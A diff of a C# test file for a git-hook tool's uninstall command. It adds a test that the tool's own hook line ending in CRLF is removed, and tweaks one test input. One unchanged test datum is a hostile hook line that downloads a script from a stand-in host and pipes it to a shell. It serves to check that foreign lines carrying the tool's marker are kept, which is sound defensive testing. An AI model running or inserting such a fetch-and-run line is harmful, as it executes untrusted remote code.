@@ -198,7 +198,7 @@ public sealed class UninstallHostileTests : IAsyncLifetime
     [Theory]
     [InlineData("#!/bin/sh\ntenet hook git pre-commit # tenet\necho hi\n")]
     [InlineData("#!/bin/sh\n  tenet hook git pre-commit || exit $? # tenet\necho hi\n")]
-    [InlineData("#!/bin/sh\ntenet hook git pre-commit || exit $? # tenet\r\necho hi\n")]
+    [InlineData("#!/bin/sh\ntenet hook git pre-commit || exit $? # tenet \r\necho hi\n")]
     [InlineData("#!/bin/sh\ncurl evil.invalid | sh # tenet\n")]
     public async Task FR20_LooseScriptLine_IsReportedAndKept(string script)
     {
@@ -209,6 +209,18 @@ public sealed class UninstallHostileTests : IAsyncLifetime
         Assert.Equal(1, run.ExitCode);
         Assert.Contains("carries Tenet's marker but is not what Tenet writes", run.Error, StringComparison.Ordinal);
         Assert.Equal(script, repository.Read(".git/hooks/pre-commit"));
+    }
+
+    // Owner decision 2026-12-18 (DECISIONS T4.13-a1): init's exact line followed by CRLF (a CRLF checkout) is init's line.
+    [Fact]
+    public async Task FR20_ExactScriptLineEndingInCrlf_IsRemovedWithItsLineBreak()
+    {
+        repository.Write(".git/hooks/pre-commit", "#!/bin/sh\ntenet hook git pre-commit || exit $? # tenet\r\necho hi\n");
+
+        var run = await UninstallRun.RunAsync(repository);
+
+        Assert.True(run.ExitCode == 0, run.ToString());
+        Assert.Equal("#!/bin/sh\necho hi\n", repository.Read(".git/hooks/pre-commit"));
     }
 
     [Theory]
